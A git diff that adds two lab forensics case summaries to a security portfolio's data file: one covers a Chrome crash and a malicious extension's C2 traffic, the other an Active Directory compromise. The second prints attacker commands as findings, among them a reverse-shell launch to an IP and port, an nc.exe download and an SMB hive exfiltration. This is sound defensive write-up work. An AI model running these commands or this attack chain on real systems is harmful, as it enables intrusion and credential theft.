@@ -20,6 +20,65 @@ export interface CaseFile {
 
 export const cases: CaseFile[] = [
   {
+    id: 'cf-sherlock-broken-tab',
+    codename: 'Sherlock: Broken Tab — CVE-2026-2441 Crash & Mythic C2 Extension',
+    domain: 'dfir',
+    date: '2026-12',
+    summary:
+      'Browser crash forensics & malware RE (HTB Sherlock #1966, 13/13 tasks). Dissected Chrome 144.0.7559.133 Crashpad minidump via x64 .pdata unwinding to trace CVE-2026-2441 (CSSFontFeatureValuesMap UAF in blink::String::operator=+0x18), deobfuscated the malicious Course-Downloader extension, and decrypted Mythic WebSocket AES-256-CBC traffic to recover exfiltrated payment data.',
+    role: 'Lead DFIR & Browser Forensics Analyst',
+    techniques: [
+      { attackId: 'T1189', name: 'Drive-by Compromise (CVE-2026-2441)' },
+      { attackId: 'T1176', name: 'Browser Extensions (Manifest V3 + Native Host)' },
+      { attackId: 'T1539', name: 'Steal Web Session Cookie (dump_cookies)' },
+      { attackId: 'T1573.001', name: 'Encrypted Channel: AES-256-CBC WebSocket C2' },
+    ],
+    writeup: `### HTB Sherlock: Broken Tab (ID: 1966 — Medium) — 13/13 Tasks Verified
+
+**Executive Summary**
+On \`2026-10-23 10:04:07 UTC\`, the victim visited \`http://cdn-research.lab.ru:8000/web-exploitation.html\` in Chrome \`144.0.7559.133\`, triggering a renderer access violation (\`0xC0000005\`) captured in Crashpad minidump \`099e48ce-0778-4b92-acb4-8754f2c18ba4.dmp\`.
+
+**Crash Dump & x64 Stack Reconstruction (CVE-2026-2441)**
+- **Faulting Instruction:** \`chrome!blink::String::operator=+0x18\` at \`00007ffd925eb8d8\` (\`lock inc dword ptr [rax]\`) attempting to write to read-only \`.rdata\` address \`00007ffd9d1bc0c0\`.
+- **Call Stack & Object:** Invoked by \`FontFeatureValuesMapIterationSource::FetchNextItem\` (native iterator object at \`00002b340040ec50\`) via \`v8_sync_iterator_css_font_feature_values_map::NextOperationCallback\` (**CVE-2026-2441**).
+
+**Malicious Extension & Mythic C2 Decryption**
+- Auto-downloaded \`Course-Downloader.zip\` (\`mgalffcjmefjcdknieemjkkjdadillhh\`), connected to WebSocket C2 \`192.168.1.12:8081\`, and via \`invoice.bat\` -> \`install.py\` registered Native Messaging Host \`util_bridge.exe\`.
+- Extracted AES-256-CBC key \`RKO8QXxJUvBOIwdazffk0kuxaP0fU2QeDH1YGEUiVdo=\` from \`core_nbag.js\` and decrypted \`dump_cookies\` (Frame 416) revealing exfiltrated \`payment_info\`: \`{"name":"Tony","card":"3782 822463 10006","expiry":"10/27"}\`.`,
+    outcomeMetric: '13/13 tasks verified · CVE-2026-2441 minidump traced · Mythic WebSocket C2 decrypted',
+    links: [
+      { kind: 'writeup', url: '/porto-BT/writeups/sherlock-broken-tab/WRITEUP_MASTER.md', label: 'Master Playbook' },
+      { kind: 'repo', url: '/porto-BT/writeups/sherlock-broken-tab/decrypt_mythic_ws.py', label: 'decrypt_mythic_ws.py' },
+    ],
+  },
+  {
+    id: 'cf-sherlock-sasync',
+    codename: 'Sherlock: SaSync — MSSQL → Shadow Credentials → KCD & DCSync',
+    domain: 'dfir',
+    date: '2026-12',
+    summary:
+      'End-to-end Active Directory & network forensics (HTB Sherlock #1692, 17/17 tasks). Reconstructed MSSQL sa compromise & xp_cmdshell foothold, SigmaPotato SYSTEM escalation, SAM/SYSTEM/SECURITY SMB exfiltration, Shadow Credentials on websvc, Kerberos Constrained Delegation (S4U2Proxy) to DC2, PsExec lateral movement, and DCSync.',
+    role: 'Lead AD DFIR Investigator',
+    techniques: [
+      { attackId: 'T1505.001', name: 'SQL Stored Procedures (xp_cmdshell)' },
+      { attackId: 'T1098', name: 'Account Manipulation (Shadow Credentials)' },
+      { attackId: 'T1558', name: 'Kerberos Constrained Delegation (S4U2Proxy)' },
+      { attackId: 'T1003.006', name: 'OS Credential Dumping: DCSync' },
+    ],
+    writeup: `### HTB Sherlock: SaSync (ID: 1692 — Medium) — 17/17 Tasks Verified
+
+**Executive Summary**
+Reconstructed a full child-domain compromise in \`DB-TEST.SHANOCORP.HTB\` originating from internal developer beachhead \`192.168.186.135\` starting at \`2026-03-09 19:26:26 UTC\`.
+
+**Attack Chain Reconstructed (PCAP + SqlSvr/DC2 EVTX)**
+- **Initial Access & Escalation:** MSSQL brute force -> \`xp_cmdshell\` via \`sqlservr.exe\` (\`19:27:24 UTC\`) -> \`http://192.168.186.135:9999/nc.exe\` interactive shell (\`19:27:59 UTC\`) -> \`.\\SigmaPotato.exe --revshell 192.168.186.135 5555\` -> SMB hive exfil via \`net use n: \\\\192.168.186.135\\DevMachine /user:dev01 dev01\`.
+- **AD Escalation & Domain Compromise:** Credential stuffing compromised \`DB-TEST\\rumen.katincharov\` (\`19:31:01 UTC\`) -> LDAP write to \`msDS-KeyCredentialLink\` on \`DB-TEST.SHANOCORP.HTB\\websvc\` -> **Kerberos constrained delegation, S4U2Proxy** impersonating \`Administrator\` (Logon GUID \`c95ca50a-461f-771a-5f05-918141638369\`) -> PsExec service \`vpHM\` on \`DC2\` (\`19:36:57 UTC\`) -> \`mimikatz.exe\` DCSync \`EID 4662\` (\`19:39:50 UTC\`) -> \`Get-ADTrust -Filter *\`.`,
+    outcomeMetric: '17/17 tasks verified · Full MSSQL → Shadow Credentials → S4U2Proxy → DCSync timeline',
+    links: [
+      { kind: 'writeup', url: '/porto-BT/writeups/sherlock-sasync/WRITEUP_MASTER.md', label: 'Master Playbook' },
+    ],
+  },
+  {
     id: 'cf-xloader-invoice-2026',
     codename: 'Case: Invoice Phishing → Fileless XLoader',
     domain: 'malware',
